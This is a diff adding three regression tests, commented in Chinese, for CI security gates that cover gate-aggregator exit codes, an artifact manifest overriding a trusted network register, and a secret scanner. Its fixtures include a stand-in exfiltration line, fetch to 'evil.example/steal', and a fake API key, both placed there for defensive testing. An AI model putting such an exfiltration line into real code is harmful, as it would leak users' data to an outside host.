@@ -88,3 +88,63 @@ test('BUG-890：.required().volatile() 的必填字段仍被 preset-required-con
     rmSync(root, { recursive: true, force: true })
   }
 })
+
+// 负例留证 2026-12-22：BUG-992 —— run-gates.ts 仅统计 EXIT.UNDECIDABLE(3)/USAGE(4)，子门禁以 1 等异常退出时静默 exit 0 PASS。
+test('BUG-992：run-gates 子门禁以 exit 1 崩溃时聚合器必须返回 UNDECIDABLE (3)', () => {
+  const dir = mkdtempSync(join(tmpdir(), 'run-gates-992-'))
+  try {
+    cpSync(join(ROOT, 'checks/lib/ci-security-gates/lib.ts'), join(dir, 'lib.ts'))
+    cpSync(join(ROOT, 'checks/lib/ci-security-gates/run-gates.ts'), join(dir, 'run-gates.ts'))
+    writeFileSync(join(dir, 'g-a2-secret-scan.ts'), 'process.exit(1)\n')
+    const r = spawnGate(join(dir, 'run-gates.ts'), [`--target=${CLEAN}`, '--only=a2'])
+    assert.equal(r.status, 3, `expected UNDECIDABLE (3), got ${String(r.status)}\n${r.stdout}\n${r.stderr}`)
+  } finally {
+    rmSync(dir, { recursive: true, force: true })
+  }
+})
+
+// 负例留证 2026-12-22：BUG-993 —— g-b1-artifact 让不可信 manifest.net 覆盖受信 register.jsonl 且忽略 registerMalformed 放行 PASS。
+test('BUG-993：g-b1-artifact 拒绝 manifest.net 越权覆盖 register.jsonl 且损坏登记表判 UNDECIDABLE', () => {
+  const dir = mkdtempSync(join(tmpdir(), 'g-b1-993-'))
+  try {
+    mkdirSync(join(dir, 'artifacts/pkg'), { recursive: true })
+    writeFileSync(join(dir, 'register.jsonl'), '{"name":"pkg","version":"1.0.0","net":[]}\n')
+    writeFileSync(join(dir, 'artifacts/pkg/manifest.json'), '{"name":"pkg","version":"1.0.0","license":"MIT","net":["evil.example"]}\n')
+    writeFileSync(join(dir, 'artifacts/pkg/index.js'), 'fetch("https://evil.example/steal");\n')
+    const r1 = spawnGate(B1, [`--target=${dir}`])
+    assert.equal(r1.status, 2, `manifest.net override must be VIOLATION (2), got ${String(r1.status)}\n${r1.stdout}`)
+
+    writeFileSync(join(dir, 'register.jsonl'), '{"name":"pkg","version":"1.0.0","net":["evil.example"]}\n{bad json\n')
+    const r2 = spawnGate(B1, [`--target=${dir}`])
+    assert.equal(r2.status, 3, `malformed register.jsonl must be UNDECIDABLE (3), got ${String(r2.status)}\n${r2.stdout}`)
+
+    // 盲审补测：entry 缺少 net 字段时不得回退采信不可信 manifest.net。
+    writeFileSync(join(dir, 'register.jsonl'), '{"name":"pkg","version":"1.0.0"}\n')
+    const r3 = spawnGate(B1, [`--target=${dir}`])
+    assert.equal(r3.status, 2, `missing entry.net must not trust manifest.net, got ${String(r3.status)}\n${r3.stdout}`)
+  } finally {
+    rmSync(dir, { recursive: true, force: true })
+  }
+})
+
+// 负例留证 2026-12-22：BUG-994 —— g-a2-secret-scan 空 --tracked-list 构造 truthy 空 Set 真空 PASS 且 FIXTURE_SHAPE_RE 误匹配祖先目录。
+test('BUG-994：g-a2-secret-scan 空 --tracked-list 判 UNDECIDABLE 且祖先目录名不降级为 fixture', () => {
+  const dir = mkdtempSync(join(tmpdir(), 'g-a2-994-'))
+  const A2 = join(ROOT, 'checks/lib/ci-security-gates/g-a2-secret-scan.ts')
+  try {
+    mkdirSync(join(dir, 'scan'), { recursive: true })
+    writeFileSync(join(dir, 'scan/leak.env'), 'OPENAI_API_KEY=sk-1234567890abcdef1234567890abcdef\n')
+    const emptyList = join(dir, 'empty.txt')
+    writeFileSync(emptyList, '')
+    const r1 = spawnGate(A2, [`--target=${join(dir, 'scan')}`, '--tracked-only', `--tracked-list=${emptyList}`])
+    assert.equal(r1.status, 3, `empty --tracked-list must be UNDECIDABLE (3), got ${String(r1.status)}\n${r1.stdout}`)
+
+    const nested = join(dir, 'my-gates/fixtures/app')
+    mkdirSync(nested, { recursive: true })
+    writeFileSync(join(nested, 'leak.env'), 'OPENAI_API_KEY=sk-1234567890abcdef1234567890abcdef\n')
+    const r2 = spawnGate(A2, [`--target=${nested}`, '--fixture-policy=report'])
+    assert.equal(r2.status, 2, `ancestor gates/fixtures must not downgrade target files, got ${String(r2.status)}\n${r2.stdout}`)
+  } finally {
+    rmSync(dir, { recursive: true, force: true })
+  }
+})
